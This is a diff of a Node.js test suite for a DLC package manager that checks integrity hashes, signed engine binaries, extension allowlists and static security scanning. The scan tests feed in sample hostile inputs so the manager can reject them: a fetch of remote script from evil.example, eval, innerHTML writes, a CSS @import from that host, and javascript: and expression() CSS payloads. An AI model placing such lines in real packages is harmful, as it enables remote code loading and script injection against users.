@@ -8,8 +8,9 @@ import vm from 'node:vm';
 import { createRequire } from 'node:module';
 import {
   activateDlcPackage, deactivateDlcPackage, discoverDlcPacks, getDlcRootDir, getThemeManifest,
-  importOfflineZip, uninstallDlcPackage, uninstallPack, validateDlcPackManifest, verifyDlcPackage,
+  importOfflineZip, installLocalEngineDlc, parseSafeZipBuffer, uninstallDlcPackage, uninstallPack, validateDlcPackManifest, verifyDlcPackage,
 } from '../src/dlc/dlc-manager.mjs';
+import { DLC_PARADIGM_REGISTRY } from '../src/dlc/dlc-paradigm.mjs';
 
 const require = createRequire(import.meta.url);
 const cdp = require('../cdp.js');
@@ -54,12 +55,29 @@ function validManifest(id, extra = {}) {
 function installPack(root, id, manifest, files = {}) {
   const dir = path.join(root, id);
   fs.mkdirSync(dir, { recursive: true });
-  fs.writeFileSync(path.join(dir, 'dlc.manifest.json'), JSON.stringify(manifest));
-  for (const [rel, data] of Object.entries(files)) {
+  const payloads = Object.keys(files).length ? files : { 'fixture.txt': 'fixture' };
+  const integrity = Object.fromEntries(Object.entries(payloads).map(([rel, data]) => [rel, crypto.createHash('sha256').update(data).digest('hex')]));
+  fs.writeFileSync(path.join(dir, 'dlc.manifest.json'), JSON.stringify({ ...manifest, integrity: { algorithm: 'sha256', files: integrity } }));
+  for (const [rel, data] of Object.entries(payloads)) {
     const file = path.join(dir, ...rel.split('/'));
     fs.mkdirSync(path.dirname(file), { recursive: true }); fs.writeFileSync(file, data);
   }
   return dir;
+}
+
+function packageManifest(id, kind, files, extra = {}) {
+  const integrity = Object.fromEntries(Object.entries(files).map(([rel, data]) => [rel, crypto.createHash('sha256').update(data).digest('hex')]));
+  const compat = kind === 'engine-dlc' ? { platforms: ['win32'], arch: ['x64'] } : undefined;
+  return {
+    ...validManifest(id, { ...extra, kind, ...(compat ? { compat } : {}) }),
+    integrity: { algorithm: 'sha256', files: integrity },
+  };
+}
+
+function writePackageZip(root, manifest, files, fileName = 'dlc.manifest.json') {
+  const archive = path.join(root, `${manifest.id}.zip`);
+  fs.writeFileSync(archive, buildZip({ [fileName]: JSON.stringify(manifest), ...files }));
+  return archive;
 }
 
 test('DLC root, manifest compatibility and structured platform/version validation', () => {
@@ -90,20 +108,39 @@ test('DLC lifecycle verifies declared hashes and reports missing or tampered fil
   } finally { fs.rmSync(root, { recursive: true, force: true }); }
 });
 
-test('offline ZIP integrity is checked before writes and engine binaries require an engine manifest', () => {
+test('offline engine ZIPs require a declared digest and an injected signed release', () => {
   const root = tmp('zip'), archive = path.join(root, 'pack.zip');
   try {
     const content = Buffer.from('engine'), wrong = '0'.repeat(64);
-    const manifest = { ...validManifest('engine-pack', { kind: 'engine-dlc' }), integrity: { algorithm: 'sha256', files: { 'engine.exe': wrong } } };
-    fs.writeFileSync(archive, buildZip({ 'dlc.manifest.json': JSON.stringify(manifest), 'engine.exe': content }));
-    const rejected = importOfflineZip(archive, { dlcDir: path.join(root, 'dlc') });
-    assert.equal(rejected.error, 'dlc_integrity_failed'); assert.equal(fs.existsSync(path.join(root, 'dlc')), false);
-    manifest.integrity.files['engine.exe'] = crypto.createHash('sha256').update(content).digest('hex');
-    fs.writeFileSync(archive, buildZip({ 'dlc.manifest.json': JSON.stringify(manifest), 'engine.exe': content }));
-    assert.equal(importOfflineZip(archive, { dlcDir: path.join(root, 'dlc') }).ok, true);
+    const id = 'wallpaper-scene-engine', binaryPath = 'bin/obsidian-prism-wgc-bridge.exe';
+    const digest = crypto.createHash('sha256').update(content).digest('hex');
+    const manifest = {
+      ...validManifest(id, { kind: 'engine-dlc', compat: { platforms: ['win32'], arch: ['x64'] } }),
+      integrity: { algorithm: 'sha256', files: { [binaryPath]: wrong } },
+    };
+    const pack = (trustedHash) => {
+      manifest.integrity.files[binaryPath] = trustedHash;
+      fs.writeFileSync(archive, buildZip({ 'dlc.manifest.json': JSON.stringify(manifest), [binaryPath]: content }));
+    };
+    const opts = { dlcDir: path.join(root, 'dlc'), platform: 'win32', arch: 'x64' };
+    pack(wrong);
+    const rejected = importOfflineZip(archive, opts);
+    assert.equal(rejected.code, 'dlc_integrity_failed'); assert.equal(fs.existsSync(opts.dlcDir), false);
+    pack(digest);
+    const untrusted = importOfflineZip(archive, opts);
+    assert.equal(untrusted.code, 'dlc_untrusted_engine_binary'); assert.equal(fs.existsSync(opts.dlcDir), false);
+    const trustedEngineReleases = { [id]: { files: { [binaryPath]: [digest] } } };
+    assert.equal(importOfflineZip(archive, { ...opts, trustedEngineReleases }).ok, true);
+    assert.equal(verifyDlcPackage(id, { ...opts, trustedEngineReleases }).ok, true);
+
+    const unknownId = 'third-party-engine';
+    const unknownManifest = { ...manifest, id: unknownId };
+    fs.writeFileSync(archive, buildZip({ 'dlc.manifest.json': JSON.stringify(unknownManifest), [binaryPath]: content }));
+    assert.equal(importOfflineZip(archive, opts).code, 'dlc_untrusted_engine_binary');
     const themeZip = path.join(root, 'theme.zip');
-    fs.writeFileSync(themeZip, buildZip({ 'manifest.json': JSON.stringify(validManifest('plain-theme')), 'evil.exe': content }));
-    assert.equal(importOfflineZip(themeZip, { dlcDir: path.join(root, 'dlc') }).error, 'blocked_file_extension');
+    const themeFiles = { 'evil.exe': content };
+    fs.writeFileSync(themeZip, buildZip({ 'manifest.json': JSON.stringify(packageManifest('plain-theme', 'theme', themeFiles)), ...themeFiles }));
+    assert.equal(importOfflineZip(themeZip, opts).code, 'dlc_disallowed_extension');
   } finally { fs.rmSync(root, { recursive: true, force: true }); }
 });
 
@@ -121,9 +158,53 @@ test('legacy packs migrate without deleting source and remain readable when dest
   } finally { fs.rmSync(root, { recursive: true, force: true }); }
 });
 
+test('legacy local bridge migration refuses unrecognized native bytes and extra files', () => {
+  for (const includeExtraFile of [false, true]) {
+    const root = tmp('legacy-bridge'), plugin = path.join(root, 'plugin'), legacyDir = path.join(plugin, 'dlc');
+    const id = 'wallpaper-scene-engine', source = path.join(legacyDir, id), targetRoot = path.join(root, 'sidecar', 'dlc');
+    try {
+      fs.mkdirSync(path.join(source, 'bin'), { recursive: true });
+      fs.writeFileSync(path.join(source, '.dlc-meta.json'), JSON.stringify({ id, source: 'local-we-bridge', version: '1.0.0' }));
+      fs.writeFileSync(path.join(source, 'bin', 'obsidian-prism-wgc-bridge.exe'), 'untrusted binary');
+      if (includeExtraFile) fs.writeFileSync(path.join(source, 'extra.txt'), 'not controlled');
+      const result = discoverDlcPacks({ pluginDir: plugin, legacyDlcDir: legacyDir, dlcDir: targetRoot });
+      assert.equal(result.packs.length, 1);
+      assert.equal(result.packs[0].corrupted, true);
+      assert.equal(fs.existsSync(path.join(source, 'dlc.manifest.json')), false);
+      assert.equal(fs.existsSync(path.join(targetRoot, id)), false);
+    } finally { fs.rmSync(root, { recursive: true, force: true }); }
+  }
+});
+
+test('local engine mode writes a complete receipt manifest, preserves rendered-cache mp4s, and blocks non-mp4 in rendered-cache', () => {
+  const root = tmp('local-engine'), dlcDir = path.join(root, 'dlc');
+  const opts = { dlcDir, platform: 'win32', arch: 'x64' };
+  try {
+    const first = installLocalEngineDlc('wallpaper-scene-engine', opts);
+    assert.equal(first.ok, true);
+    assert.equal(verifyDlcPackage('wallpaper-scene-engine', opts).ok, true);
+    const metaPath = path.join(dlcDir, 'wallpaper-scene-engine', '.dlc-meta.json');
+    assert.equal(JSON.parse(fs.readFileSync(metaPath, 'utf8')).source, 'local-we-bridge');
+    const cacheDir = path.join(dlcDir, 'wallpaper-scene-engine', 'rendered-cache');
+    fs.mkdirSync(cacheDir, { recursive: true });
+    fs.writeFileSync(path.join(cacheDir, '123456_abcdef.mp4'), Buffer.from('mp4-cache'));
+    assert.equal(verifyDlcPackage('wallpaper-scene-engine', opts).ok, true);
+    const second = installLocalEngineDlc('wallpaper-scene-engine', opts);
+    assert.equal(second.ok, true);
+    assert.equal(fs.existsSync(path.join(cacheDir, '123456_abcdef.mp4')), true);
+    assert.equal(verifyDlcPackage('wallpaper-scene-engine', opts).ok, true);
+    fs.writeFileSync(path.join(cacheDir, 'evil.exe'), Buffer.from('MZ'));
+    const poisoned = verifyDlcPackage('wallpaper-scene-engine', opts);
+    assert.equal(poisoned.ok, false);
+    assert.equal(poisoned.code, 'dlc_disallowed_extension');
+  } finally { fs.rmSync(root, { recursive: true, force: true }); }
+});
+
 test('uninstall awaits runtime and window cleanup, verifies deletion and applies preferences policy', async () => {
   const root = tmp('uninstall'), dlcDir = path.join(root, 'dlc'), configDir = path.join(root, 'config');
-  fs.mkdirSync(configDir); const id = 'scene-pack'; installPack(dlcDir, id, validManifest(id));
+  fs.mkdirSync(configDir); const id = 'wallpaper-scene-engine';
+  const engineManifest = validManifest(id, { kind: 'engine-dlc', compat: { platforms: [process.platform], arch: [process.arch] } });
+  installPack(dlcDir, id, engineManifest);
   const wallpaperPath = path.join(configDir, 'obsidian-prism-wallpaper.json');
   fs.writeFileSync(wallpaperPath, JSON.stringify({ slots: { dark: { source: { kind: 'scene', id }, mediaType: 'video' }, light: { kind: 'builtin', builtinId: 'classic' } } }));
   const prefsPath = path.join(configDir, 'obsidian-prism-we-props.json'); fs.writeFileSync(prefsPath, '{"keep":true}');
@@ -158,7 +239,7 @@ test('locked uninstall reports a truthful failure with localized humanError', as
     for (const locale of ['zh-CN', 'zh-TW', 'en', 'ja', 'ko', 'es', 'fr', 'de', 'tr']) {
       const localized = await uninstallDlcPackage(id, { dlcDir, locale, retryDelaysMs: [], rmSyncImpl() { const error = new Error('busy'); error.code = 'EPERM'; throw error; } });
       assert.deepEqual(Object.keys(localized.humanError).sort(), ['action', 'message', 'what', 'why']);
-      if (locale === 'en') assert.doesNotMatch(JSON.stringify(localized.humanError), /[\u3400-\u9fff]/);
+      if (['en', 'es', 'fr', 'de', 'tr'].includes(locale)) assert.doesNotMatch(JSON.stringify(localized.humanError), /[\u3400-\u9fff]/);
     }
   } finally { fs.rmSync(root, { recursive: true, force: true }); }
 });
@@ -185,7 +266,7 @@ test('legacy packs do not reappear after explicit uninstall and tombstone clears
   const dlcDir = path.join(root, 'sidecar', 'dlc'), id = 'zombie-pack';
   try {
     installPack(legacyDir, id, validManifest(id, { capabilities: { palette: true } }), { 'theme.css': 'body{}' });
-    const opts = { pluginDir: plugin, legacyDlcDir: legacyDir, dlcDir };
+    const opts = { pluginDir: plugin, legacyDlcDir: legacyDir, dlcDir, geminiConfigDir: path.join(root, 'config') };
     assert.equal(discoverDlcPacks(opts).packs.length, 1);
     assert.equal(fs.existsSync(path.join(dlcDir, id)), true);
 
@@ -204,7 +285,9 @@ test('legacy packs do not reappear after explicit uninstall and tombstone clears
 
     // Explicit offline ZIP reinstall clears the tombstone cleanly
     const zipPath = path.join(root, 'reinstall.zip');
-    fs.writeFileSync(zipPath, buildZip({ 'dlc.manifest.json': JSON.stringify(validManifest(id, { capabilities: { palette: true } })), 'theme.css': 'body{color:#fff}' }));
+    const reinstallFiles = { 'theme.css': 'body{color:#fff}' };
+    const reinstallManifest = packageManifest(id, 'theme', reinstallFiles, { capabilities: { palette: true } });
+    fs.writeFileSync(zipPath, buildZip({ 'dlc.manifest.json': JSON.stringify(reinstallManifest), ...reinstallFiles }));
     assert.equal(importOfflineZip(zipPath, opts).ok, true);
     assert.equal(discoverDlcPacks(opts).packs.length, 1);
   } finally { fs.rmSync(root, { recursive: true, force: true }); }
@@ -218,7 +301,7 @@ test('uninstall clears read-only bits cleanly across canonical and legacy DLC di
     const canPack = installPack(dlcDir, id, validManifest(id), { 'bin/helper.txt': 'locked-ro' });
     fs.chmodSync(path.join(legPack, 'bin', 'helper.txt'), 0o444);
     fs.chmodSync(path.join(canPack, 'bin', 'helper.txt'), 0o444);
-    const res = await uninstallDlcPackage(id, { dlcDir, pluginDir: plugin, legacyDlcDir: legacyDir, retryDelaysMs: [10] });
+    const res = await uninstallDlcPackage(id, { dlcDir, pluginDir: plugin, legacyDlcDir: legacyDir, geminiConfigDir: path.join(root, 'config'), retryDelaysMs: [10] });
     assert.equal(res.ok, true);
     assert.equal(fs.existsSync(legPack), false);
     assert.equal(fs.existsSync(canPack), false);
@@ -229,13 +312,14 @@ test('uninstall clears read-only bits cleanly across canonical and legacy DLC di
 
 test('legacy empty DELETE_PENDING shell allows uninstall to tombstone and revert while real legacy files still fail closed', async () => {
   const root = tmp('legacy-shell'), plugin = path.join(root, 'plugin'), legacyDir = path.join(plugin, 'dlc');
-  const dlcDir = path.join(root, 'sidecar', 'dlc'), configDir = path.join(root, 'config'), id = 'shell-pack';
+  const dlcDir = path.join(root, 'sidecar', 'dlc'), configDir = path.join(root, 'config'), id = 'wallpaper-scene-engine';
+  const engineManifest = validManifest(id, { kind: 'engine-dlc', compat: { platforms: [process.platform], arch: [process.arch] } });
   fs.mkdirSync(configDir, { recursive: true });
   const wpCfg = path.join(configDir, 'obsidian-prism-wallpaper.json');
   try {
     // 1) Legacy dir containing real manifest/file locked EPERM -> MUST still fail with dlc_files_locked
-    const canPack = installPack(dlcDir, id, validManifest(id));
-    const legPack = installPack(legacyDir, id, validManifest(id), { 'bin/app.exe': 'bin' });
+    const canPack = installPack(dlcDir, id, engineManifest);
+    const legPack = installPack(legacyDir, id, engineManifest, { 'bin/helper.txt': 'bin' });
     const blocked = await uninstallDlcPackage(id, {
       dlcDir, pluginDir: plugin, legacyDlcDir: legacyDir, geminiConfigDir: configDir, retryDelaysMs: [],
       rmSyncImpl(target, options) {
@@ -265,6 +349,165 @@ test('legacy empty DELETE_PENDING shell allows uninstall to tombstone and revert
   } finally {
     fs.rmSync(root, { recursive: true, force: true });
   }
+});
+
+test('DLC paradigm registry contains only its three frozen package kinds', () => {
+  assert.deepEqual(Object.keys(DLC_PARADIGM_REGISTRY).sort(), ['engine-dlc', 'theme', 'ui-addon']);
+  assert.deepEqual(DLC_PARADIGM_REGISTRY['ui-addon'].allowedExtensions, ['.js', '.css', '.json', '.png', '.webp', '.woff2', '.glsl', '.md', '.txt']);
+  assert.deepEqual(DLC_PARADIGM_REGISTRY.theme.allowedExtensions, ['.css', '.json', '.png', '.webp', '.woff2', '.glsl', '.md', '.txt']);
+  assert.deepEqual(DLC_PARADIGM_REGISTRY['engine-dlc'].allowedExtensions, ['.exe', '.dll', '.node', '.json', '.txt', '.md']);
+  assert.ok(Object.isFrozen(DLC_PARADIGM_REGISTRY));
+  assert.ok(Object.values(DLC_PARADIGM_REGISTRY).every((kind) => Object.isFrozen(kind) && Object.isFrozen(kind.allowedExtensions)));
+  assert.equal(parseSafeZipBuffer(Buffer.alloc(0), { kind: 'addon' }).error, 'dlc_unknown_kind');
+});
+
+test('unknown kinds, missing integrity, and undeclared ZIP files fail before installation', () => {
+  const root = tmp('closed-manifest');
+  try {
+    for (const [index, kind] of ['addon', 'custom', ''].entries()) {
+      const id = `unknown-kind-${index}`;
+      const manifest = packageManifest(id, 'theme', { 'payload.txt': 'declared' });
+      manifest.kind = kind;
+      const result = importOfflineZip(writePackageZip(root, manifest, { 'payload.txt': 'declared' }), { dlcDir: path.join(root, 'dlc') });
+      assert.equal(result.ok, false);
+      assert.equal(result.code, 'dlc_unknown_kind');
+      assert.deepEqual(Object.keys(result.humanError).sort(), ['action', 'message', 'what', 'why']);
+      assert.equal(fs.existsSync(path.join(root, 'dlc', id)), false);
+    }
+
+    for (const integrity of [undefined, { algorithm: 'sha256', files: {} }]) {
+      const id = integrity ? 'empty-integrity' : 'missing-integrity';
+      const manifest = { ...validManifest(id), ...(integrity ? { integrity } : {}) };
+      const result = importOfflineZip(writePackageZip(root, manifest, {}), { dlcDir: path.join(root, 'dlc') });
+      assert.equal(result.ok, false);
+      assert.equal(result.code, 'dlc_integrity_missing');
+      assert.equal(fs.existsSync(path.join(root, 'dlc', id)), false);
+    }
+
+    const id = 'extra-payload';
+    const declared = { 'declared.txt': 'listed' }, manifest = packageManifest(id, 'theme', declared);
+    const result = importOfflineZip(writePackageZip(root, manifest, { ...declared, 'extra.txt': 'unlisted' }), { dlcDir: path.join(root, 'dlc') });
+    assert.equal(result.ok, false);
+    assert.equal(result.code, 'dlc_undeclared_file');
+    assert.equal(fs.existsSync(path.join(root, 'dlc', id)), false);
+
+    const stateFiles = { 'nested/.dlc-meta.json': 'forbidden runtime state' };
+    const stateManifest = packageManifest('nested-state', 'theme', stateFiles);
+    const stateResult = importOfflineZip(writePackageZip(root, stateManifest, stateFiles), { dlcDir: path.join(root, 'dlc') });
+    assert.equal(stateResult.ok, false);
+    assert.equal(fs.existsSync(path.join(root, 'dlc', 'nested-state')), false);
+  } finally { fs.rmSync(root, { recursive: true, force: true }); }
+});
+
+test('positive extension allowlists reject unsupported and extensionless entries for every kind', () => {
+  const root = tmp('extensions');
+  try {
+    const extensions = ['.py', '.html', '.lnk', '.zip', ''];
+    for (const kind of ['ui-addon', 'theme', 'engine-dlc']) {
+      for (const [index, extension] of extensions.entries()) {
+        const id = kind === 'engine-dlc' ? 'wallpaper-scene-engine' : `bad-${kind}-${index}`;
+        const file = extension ? `payload${extension}` : 'extensionless';
+        const files = { [file]: 'blocked' }, manifest = packageManifest(id, kind, files);
+        const result = importOfflineZip(writePackageZip(root, manifest, files), {
+          dlcDir: path.join(root, kind, String(index), 'dlc'), platform: 'win32', arch: 'x64',
+        });
+        assert.equal(result.ok, false, `${kind} must reject ${file}`);
+        assert.equal(result.code, 'dlc_disallowed_extension');
+      }
+    }
+
+    const themeFiles = { 'payload.js': 'export const value = 1;' };
+    const themeResult = importOfflineZip(writePackageZip(root, packageManifest('scripted-theme', 'theme', themeFiles), themeFiles), { dlcDir: path.join(root, 'theme-only') });
+    assert.equal(themeResult.code, 'dlc_disallowed_extension');
+  } finally { fs.rmSync(root, { recursive: true, force: true }); }
+});
+
+test('static scans reject executable UI code, unsafe URLs, and unsafe CSS in both visual package kinds', () => {
+  const root = tmp('static-scan');
+  try {
+    const scripts = [
+      'document.body.innerHTML = "x";',
+      'eval("x");',
+      'new Function("return 1")();',
+      'fetch("https://evil.example/x.js");',
+      'fetch("data:text/html,<script>x</script>");',
+    ];
+    for (const [index, script] of scripts.entries()) {
+      const id = `unsafe-script-${index}`, files = { 'entry.js': script };
+      const result = importOfflineZip(writePackageZip(root, packageManifest(id, 'ui-addon', files), files), { dlcDir: path.join(root, id, 'dlc') });
+      assert.equal(result.code, 'dlc_static_security_failed');
+    }
+    const cssFiles = ['body { color: 雪; }', 'div:has(span) { color: red; }', '@import url(https://evil.example/theme.css);'];
+    for (const kind of ['ui-addon', 'theme']) {
+      for (const [index, css] of cssFiles.entries()) {
+        const id = `unsafe-css-${kind}-${index}`, files = { 'theme.css': css };
+        const result = importOfflineZip(writePackageZip(root, packageManifest(id, kind, files), files), { dlcDir: path.join(root, id, 'dlc') });
+        assert.equal(result.code, 'dlc_static_security_failed');
+      }
+    }
+    for (const css of ['a { color: javascript:alert(1); }', 'a { width: expression(alert(1)); }']) {
+      const files = { 'theme.css': css };
+      assert.equal(importOfflineZip(writePackageZip(root, packageManifest('active-theme', 'theme', files), files), { dlcDir: path.join(root, 'active-theme', 'dlc') }).code, 'dlc_static_security_failed');
+    }
+    const allowedFiles = { 'entry.js': 'fetch("https://rmvdesi.github.io/obsidian-prism/a"); fetch("http://127.0.0.1:4312/status");' };
+    assert.equal(importOfflineZip(writePackageZip(root, packageManifest('allowed-urls', 'ui-addon', allowedFiles), allowedFiles), { dlcDir: path.join(root, 'allowed-urls', 'dlc') }).ok, true);
+  } finally { fs.rmSync(root, { recursive: true, force: true }); }
+});
+
+test('all package kinds install, verify, activate, deactivate, and apply symmetric uninstall fallbacks', async () => {
+  const root = tmp('kind-lifecycle'), dlcDir = path.join(root, 'dlc'), configDir = path.join(root, 'config');
+  fs.mkdirSync(configDir, { recursive: true });
+  try {
+    const uiId = 'periodic-keyboard-3d', uiFiles = { 'entry.js': 'export const mode = "3d";' };
+    fs.writeFileSync(path.join(configDir, 'config.json'), JSON.stringify({ periodicModelPicker: 'keyboard3d' }));
+    const uiManifest = packageManifest(uiId, 'ui-addon', uiFiles, { parentModule: 'periodicModelPicker' });
+    assert.equal(importOfflineZip(writePackageZip(root, uiManifest, uiFiles), { dlcDir }).ok, true);
+    const uiEvents = [];
+    assert.equal((await activateDlcPackage(uiId, { dlcDir, activate: () => uiEvents.push('activate') })).ok, true);
+    assert.equal((await deactivateDlcPackage(uiId, { dlcDir, deactivate: () => uiEvents.push('deactivate') })).deactivated, true);
+    const uiUninstall = await uninstallDlcPackage(uiId, { dlcDir, geminiConfigDir: configDir });
+    assert.equal(uiUninstall.ok, true);
+    assert.deepEqual(uiEvents, ['activate', 'deactivate']);
+    assert.equal(JSON.parse(fs.readFileSync(path.join(configDir, 'config.json'), 'utf8')).periodicModelPicker, 'standard');
+    assert.equal(fs.existsSync(path.join(dlcDir, uiId)), false);
+
+    const themeId = 'aurora-theme', themeFiles = { 'theme.css': 'body { color: #fff; }' };
+    fs.writeFileSync(path.join(configDir, 'config.json'), JSON.stringify({ themeId }));
+    assert.equal(importOfflineZip(writePackageZip(root, packageManifest(themeId, 'theme', themeFiles), themeFiles), { dlcDir }).ok, true);
+    assert.equal((await activateDlcPackage(themeId, { dlcDir })).ok, true);
+    assert.equal((await deactivateDlcPackage(themeId, { dlcDir })).deactivated, true);
+    assert.equal((await uninstallDlcPackage(themeId, { dlcDir, geminiConfigDir: configDir })).ok, true);
+    assert.equal(JSON.parse(fs.readFileSync(path.join(configDir, 'config.json'), 'utf8')).themeId, 'classic');
+    assert.equal(fs.existsSync(path.join(dlcDir, themeId)), false);
+
+    const engineId = 'wallpaper-scene-engine', binaryPath = 'bin/obsidian-prism-wgc-bridge.exe';
+    const engineBytes = Buffer.from('verified engine fixture'), engineHash = crypto.createHash('sha256').update(engineBytes).digest('hex');
+    const engineFiles = { [binaryPath]: engineBytes }, engineManifest = packageManifest(engineId, 'engine-dlc', engineFiles);
+    const trustedEngineReleases = { [engineId]: { files: { [binaryPath]: [engineHash] } } };
+    fs.writeFileSync(path.join(configDir, 'obsidian-prism-wallpaper.json'), JSON.stringify({
+      slots: { dark: { source: { kind: 'scene', id: engineId } }, light: { source: { kind: 'scene', id: engineId } } },
+    }));
+    const prefsPath = path.join(configDir, 'obsidian-prism-we-props.json');
+    fs.writeFileSync(prefsPath, '{"keep":true}');
+    assert.equal(importOfflineZip(writePackageZip(root, engineManifest, engineFiles), { dlcDir, platform: 'win32', arch: 'x64', trustedEngineReleases }).ok, true);
+    const engineOpts = { dlcDir, platform: 'win32', arch: 'x64', trustedEngineReleases };
+    assert.equal(verifyDlcPackage(engineId, engineOpts).ok, true);
+    assert.equal((await activateDlcPackage(engineId, engineOpts)).ok, true);
+    assert.equal((await deactivateDlcPackage(engineId, engineOpts)).deactivated, true);
+    const order = [];
+    const engineUninstall = await uninstallDlcPackage(engineId, {
+      ...engineOpts, geminiConfigDir: configDir,
+      async stopRuntime() { order.push('stop'); },
+      async cleanupSceneWindows() { order.push('windows'); },
+      rmSyncImpl(target, options) { order.push('remove'); fs.rmSync(target, options); },
+    });
+    assert.equal(engineUninstall.ok, true);
+    assert.deepEqual(order, ['stop', 'windows', 'remove']);
+    const wallpaper = JSON.parse(fs.readFileSync(path.join(configDir, 'obsidian-prism-wallpaper.json'), 'utf8'));
+    for (const side of ['dark', 'light']) assert.deepEqual(wallpaper.slots[side].source, { kind: 'builtin', builtinId: 'obsidian-caustics' });
+    assert.equal(fs.readFileSync(prefsPath, 'utf8'), '{"keep":true}');
+    assert.equal(fs.existsSync(path.join(dlcDir, engineId)), false);
+  } finally { fs.rmSync(root, { recursive: true, force: true }); }
 });
 
 test('installer manifests protect the DLC directory', () => {
